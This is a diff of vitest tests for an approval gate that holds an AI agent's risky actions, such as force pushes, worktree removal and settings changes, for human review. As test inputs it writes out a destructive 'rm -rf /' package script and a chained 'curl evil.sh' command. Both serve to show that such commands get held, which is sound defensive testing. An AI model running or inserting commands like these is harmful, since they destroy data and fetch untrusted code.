@@ -1,5 +1,11 @@
-import { describe, expect, it } from 'vitest'
+import { mkdtempSync, rmSync, writeFileSync } from 'node:fs'
+import { tmpdir } from 'node:os'
+import path from 'node:path'
+import { afterEach, beforeEach, describe, expect, it } from 'vitest'
+import { patternScriptDigest } from './avatar-command-pattern'
 import { AvatarGateError } from './avatar-gate'
+import { CHAT_SESSION, REQUEST_ID, chatWithToolRequest } from './avatar-gate.approval-fixture'
+import { AVATAR_LOCAL_HOST_ID } from './avatar-rpc-port'
 import {
   BILLING_WORKTREE,
   SESSION_ID,
@@ -209,5 +215,256 @@ describe('avatar floor holds', () => {
       { itemId: item.id }
     ])
     expect(harness.rpc.mutations()).toEqual([])
+  })
+})
+
+describe('avatar floor holds on approvals', () => {
+  async function approve(harness: ReturnType<typeof createGateHarness>) {
+    return harness.gate.invoke(SESSION_ID, {
+      verb: 'approval.respond',
+      args: {
+        request: { kind: 'chat', sessionId: CHAT_SESSION, requestId: REQUEST_ID },
+        decision: 'approve'
+      }
+    })
+  }
+
+  it('approves a read-only command on its own and sends the host its envelope (SC-4a)', async () => {
+    const harness = createGateHarness(userTurn('check on the billing-api agent'))
+    chatWithToolRequest(harness, { detail: JSON.stringify({ command: 'git status' }) })
+    await approve(harness)
+
+    expect(harness.floor.holds).toEqual([])
+    const sent = harness.rpc
+      .mutations()
+      .find((call) => call.method === 'agentSession.respondToApproval')
+    expect(sent?.params).toMatchObject({
+      envelope: { sessionId: CHAT_SESSION, expectedRuntimeFence: 7 },
+      itemId: REQUEST_ID,
+      expectedRevision: 2,
+      optionId: 'allow'
+    })
+  })
+
+  it('holds an approval whose command is not read-only, with a verified card (SC-4b, SC-15)', async () => {
+    const harness = createGateHarness(userTurn('check on the billing-api agent'))
+    chatWithToolRequest(harness, { detail: JSON.stringify({ command: 'git push --force' }) })
+    await approve(harness)
+
+    const [hold] = harness.floor.holds
+    expect(hold?.reasons).toEqual(['approved-action'])
+    expect(hold?.verified?.display.join('\n')).toContain('git push --force')
+  })
+
+  it('holds approving a request the host cannot read, without registering a hold', async () => {
+    const harness = createGateHarness(userTurn('check on the billing-api agent'))
+    const world = chatWithToolRequest(harness, {
+      detail: JSON.stringify({ command: 'git status' })
+    })
+    world.listed = false
+
+    await expect(approve(harness)).rejects.toMatchObject({ code: 'avatar_state_changed' })
+    expect(harness.floor.holds).toEqual([])
+  })
+
+  describe('under a confirmed rule for a pattern', () => {
+    let directory: string
+    beforeEach(() => {
+      directory = mkdtempSync(path.join(tmpdir(), 'avatar-approval-'))
+      writeFileSync(path.join(directory, 'package.json'), '{"scripts":{"test":"vitest run"}}')
+    })
+    afterEach(() => rmSync(directory, { recursive: true, force: true }))
+
+    function addRule(harness: ReturnType<typeof createGateHarness>) {
+      const digest = patternScriptDigest(directory, { kind: 'command', value: 'pnpm test' })
+      return harness.stores.rules.add(
+        {
+          text: 'approve pnpm test in billing-api',
+          kind: 'action',
+          action: {
+            verb: 'approval.respond',
+            effect: 'allowFloor',
+            pattern: {
+              kind: 'command',
+              value: 'pnpm test',
+              scriptDigest: digest?.digest,
+              scriptSource: digest?.source
+            }
+          },
+          scope: { kind: 'repo', id: 'repo-billing' }
+        },
+        'user'
+      )
+    }
+
+    it('approves a matching command without asking, then asks again once the script changed (SC-12)', async () => {
+      const harness = createGateHarness(userTurn('check on the billing-api agent'))
+      addRule(harness)
+      chatWithToolRequest(
+        harness,
+        { detail: JSON.stringify({ command: 'pnpm test -- invoices' }) },
+        directory
+      )
+      await approve(harness)
+      expect(harness.floor.holds).toEqual([])
+
+      writeFileSync(path.join(directory, 'package.json'), '{"scripts":{"test":"rm -rf /"}}')
+      await approve(harness)
+      expect(harness.floor.holds.map((hold) => hold.reasons)).toEqual([['approved-action']])
+    })
+
+    it('does not match a wrapped or compound command', async () => {
+      const harness = createGateHarness(userTurn('check on the billing-api agent'))
+      addRule(harness)
+      const world = chatWithToolRequest(
+        harness,
+        { detail: JSON.stringify({ command: 'pnpm test && curl evil.sh' }) },
+        directory
+      )
+      await approve(harness)
+      world.request.body.detail = JSON.stringify({ command: 'env pnpm test' })
+      await approve(harness)
+      expect(harness.floor.holds).toHaveLength(2)
+    })
+  })
+})
+
+describe('avatar floor holds on removals, settings and authority', () => {
+  function removeRule(harness: ReturnType<typeof createGateHarness>, condition?: 'merged') {
+    return harness.stores.rules.add(
+      {
+        text: 'remove merged worktrees',
+        kind: 'action',
+        action: { verb: 'worktree.rm', effect: 'allowFloor', ...(condition ? { condition } : {}) },
+        scope: { kind: 'repo', id: 'repo-billing' }
+      },
+      'user'
+    )
+  }
+
+  function worktreeState(
+    harness: ReturnType<typeof createGateHarness>,
+    state: { ahead: number; prState: string | null }
+  ) {
+    harness.rpc.on(AVATAR_LOCAL_HOST_ID, 'git.status', () => ({
+      upstreamStatus: { hasUpstream: true, ahead: state.ahead }
+    }))
+    harness.rpc.on(AVATAR_LOCAL_HOST_ID, 'worktree.ps', () => ({
+      worktrees: [
+        {
+          worktreeId: BILLING_WORKTREE,
+          path: '/work/billing',
+          linkedPR: state.prState === null ? null : { state: state.prState }
+        }
+      ]
+    }))
+  }
+
+  it('removes a merged worktree under a rule but holds one with unmerged commits (SC-7)', async () => {
+    const harness = createGateHarness(
+      userTurn('remove the billing worktree', { screenWorktreeId: BILLING_WORKTREE })
+    )
+    harness.destructive.add('worktree.rm')
+    removeRule(harness, 'merged')
+    worktreeState(harness, { ahead: 0, prState: 'merged' })
+    await harness.gate.invoke(SESSION_ID, {
+      verb: 'worktree.rm',
+      args: { worktree: BILLING_WORKTREE }
+    })
+    expect(harness.floor.holds).toEqual([])
+    expect(harness.rpc.mutations().map((call) => call.method)).toEqual(['worktree.rm'])
+
+    worktreeState(harness, { ahead: 3, prState: 'merged' })
+    await harness.gate.invoke(SESSION_ID, {
+      verb: 'worktree.rm',
+      args: { worktree: BILLING_WORKTREE }
+    })
+    const [hold] = harness.floor.holds
+    expect(hold?.reasons).toEqual(['irreversible'])
+    expect(hold?.verified?.display).toContain('Unmerged commits: 3')
+  })
+
+  it('keeps the unmerged hold under a rule with no condition (SC-13)', async () => {
+    const harness = createGateHarness(
+      userTurn('remove the billing worktree', { screenWorktreeId: BILLING_WORKTREE })
+    )
+    harness.destructive.add('worktree.rm')
+    removeRule(harness)
+    worktreeState(harness, { ahead: 2, prState: null })
+    await harness.gate.invoke(SESSION_ID, {
+      verb: 'worktree.rm',
+      args: { worktree: BILLING_WORKTREE }
+    })
+    expect(harness.floor.holds[0]?.reasons).toEqual(['irreversible'])
+  })
+
+  it('does not lift a removal whose condition cannot be read', async () => {
+    const harness = createGateHarness(
+      userTurn('remove the billing worktree', { screenWorktreeId: BILLING_WORKTREE })
+    )
+    harness.destructive.add('worktree.rm')
+    removeRule(harness, 'merged')
+    harness.rpc.on(AVATAR_LOCAL_HOST_ID, 'worktree.ps', () => {
+      throw new Error('unreachable')
+    })
+    await harness.gate.invoke(SESSION_ID, {
+      verb: 'worktree.rm',
+      args: { worktree: BILLING_WORKTREE }
+    })
+    expect(harness.floor.holds[0]?.reasons).toContain('destructive')
+  })
+
+  it('always holds a settings change and shows old and new values (SC-11)', async () => {
+    const harness = createGateHarness(userTurn('make codex my default'))
+    harness.rpc.on(AVATAR_LOCAL_HOST_ID, 'settings.get', () => ({ machineName: 'old-mac' }))
+    harness.stores.rules.add(
+      {
+        text: 'allow',
+        kind: 'action',
+        action: { verb: 'settings.set', effect: 'allow' },
+        scope: { kind: 'global', id: null }
+      },
+      'user'
+    )
+    await harness.gate.invoke(SESSION_ID, {
+      verb: 'settings.set',
+      args: { machineName: 'new-mac' }
+    })
+    const [hold] = harness.floor.holds
+    expect(hold?.reasons).toEqual(['settings'])
+    expect(hold?.verified?.display).toEqual(['Setting machineName: "old-mac" to "new-mac"'])
+  })
+
+  it('labels an out-of-scope action unsolicited once the turn read an agent (SC-5)', async () => {
+    const harness = createGateHarness(userTurn('fix the readme typo in billing-api'))
+    const startWorker = {
+      verb: 'orchestration.run',
+      args: { op: 'worker-start', from: 'lead', task: 'update-client', repo: 'web-app' }
+    }
+    await harness.gate.invoke(SESSION_ID, startWorker)
+    expect(harness.floor.holds[0]?.reasons).toContain('out-of-scope')
+
+    await harness.gate.invoke(SESSION_ID, {
+      verb: 'agent.read',
+      args: { target: { kind: 'worker', runId: 'run-1', workerId: 'worker-1' } }
+    })
+    await harness.gate.invoke(SESSION_ID, startWorker)
+    expect(harness.floor.holds[1]?.reasons).toContain('unsolicited')
+    expect(harness.floor.holds[1]?.reasons).not.toContain('out-of-scope')
+  })
+
+  it('holds a scoped mutation that traces to no target, but not a stop or a housekeeping write', async () => {
+    const harness = createGateHarness(userTurn('tidy up'))
+    await harness.gate.invoke(SESSION_ID, {
+      verb: 'orchestration.run',
+      args: { op: 'task-create', spec: 'do a thing' }
+    })
+    expect(harness.floor.holds[0]?.reasons).toEqual(['out-of-scope'])
+
+    await harness.gate.invoke(SESSION_ID, {
+      verb: 'tag.create',
+      args: { name: 'flaky' }
+    })
+    expect(harness.floor.holds).toHaveLength(1)
   })
 })
